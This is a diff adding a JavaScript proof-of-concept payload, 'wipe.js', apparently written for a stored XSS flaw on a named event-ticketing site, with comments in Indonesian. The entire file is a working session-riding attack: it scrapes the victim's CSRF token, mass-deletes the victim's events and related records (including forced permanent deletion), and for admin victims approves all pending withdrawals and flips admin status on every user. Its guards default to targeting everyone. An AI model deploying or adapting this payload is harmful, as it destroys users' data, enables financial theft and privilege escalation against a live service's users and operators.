@@ -1,0 +1,79 @@
+/* ============================================================
+ * wipe.js — session-riding PoC (pintuacara.com stored XSS)
+ * Jalan di browser korban yang buka halaman injector.
+ * EDIT CONFIG DI BAWAH — semua guard ON/OFF di sini.
+ * ============================================================ */
+
+// ---------- CONFIG ----------
+// Email/substr akun yang BOLEH kena wipe. Isi '' (kosong) = SEMUA user login kena.
+const TARGET = '';
+
+// Email/substr khusus ADMIN yang boleh kena admin-abuse. Isi '' = semua admin.
+const ADMIN_TARGET = '';
+
+// ON/OFF fitur:
+const WIPE_EVENTS  = true;   // delete semua event + sub-resource milik user
+const ADMIN_ABUSE  = true;  // abuse endpoint /admin/* (approve withdrawal, toggle-admin, dll)
+const FORCE_DELETE = true;   // coba hapus permanen event via numeric ID (best-effort)
+
+// Sub-halaman per event yang di-crawl untuk ID sub-resource:
+const SUBS = ['registrations', 'attendance', 'storage', 'submissions', 'team', 'discount-codes'];
+// ----------------------------
+
+const page = async (u) => {
+  try { const r = await fetch(u); return r.ok ? await r.text() : ''; }
+  catch (e) { return ''; }
+};
+const grab = (h, re) => (h.match(re) || [])[1];
+const tok  = (h) => grab(h, /token" content="([^"]+)/) || grab(h, /_token" value="([^"]+)/);
+const del  = (u, t) => navigator.sendBeacon(u, new URLSearchParams('_method=DELETE&_token=' + t));
+const post = (u, t) => navigator.sendBeacon(u, new URLSearchParams({ _token: t }));
+
+(async () => {
+  const ev = await page('/events');          // dashboard user — redirect ke login kalau guest
+  if (!ev) return;
+  const t = tok(ev);
+  if (!t) return;
+
+  const orgHit  = WIPE_EVENTS && (TARGET === '' || ev.includes(TARGET));
+  let   admHit  = false;
+  if (ADMIN_ABUSE) {
+    const a = await fetch('/admin');         // 200 = admin, 403 = user biasa, redirect = guest
+    if (a.ok) admHit = ADMIN_TARGET === '' || ev.includes(ADMIN_TARGET);
+  }
+  if (!orgHit && !admHit) return;
+
+  /* ---------- MODE USER: wipe semua event + sub-resource ---------- */
+  if (orgHit) {
+    const slugs = [...new Set([...ev.matchAll(/events\/([\w-]+)"/g)].map(m => m[1]))]
+      .filter(s => !/^(create|check-slug|video)$/.test(s));
+    for (const s of slugs) {
+      del('/events/' + s, t);                // soft delete event
+      for (const p of SUBS) {                // crawl sub-resource → delete per item
+        const h = await page('/events/' + s + '/' + p);
+        if (!h) continue;
+        const tt = tok(h) || t;
+        for (const m of h.matchAll(new RegExp(p + '/([\\w-]+)', 'g')))
+          del('/events/' + s + '/' + p + '/' + m[1], tt);
+      }
+      if (FORCE_DELETE) {                    // permanent delete butuh numeric id
+        const ed = await page('/events/' + s + '/edit');
+        const idm = ed && (ed.match(/events\/(\d+)/) || ed.match(/"id"\s*:\s*(\d+)/) || ed.match(/event_id["'\s:=]+(\d+)/));
+        if (idm) del('/events/' + idm[1] + '/force', t);
+      }
+    }
+  }
+
+  /* ---------- MODE ADMIN: abuse endpoint /admin/* ---------- */
+  if (admHit) {
+    const w = await page('/admin/withdrawals');
+    if (w) { const wt = tok(w) || t;
+      for (const m of w.matchAll(/withdrawals\/(\d+)/g)) post('/admin/withdrawals/' + m[1] + '/approve', wt); }
+    const us = await page('/admin/users');
+    if (us) { const ut = tok(us) || t;
+      for (const m of us.matchAll(/users\/(\d+)/g)) post('/admin/users/' + m[1] + '/toggle-admin', ut); }
+    const evs = await page('/admin/events');
+    if (evs) { const vt = tok(evs) || t;
+      for (const m of evs.matchAll(/events\/(\w[\w-]*)\/featured/g)) post('/admin/events/' + m[1] + '/featured', vt); }
+  }
+})();
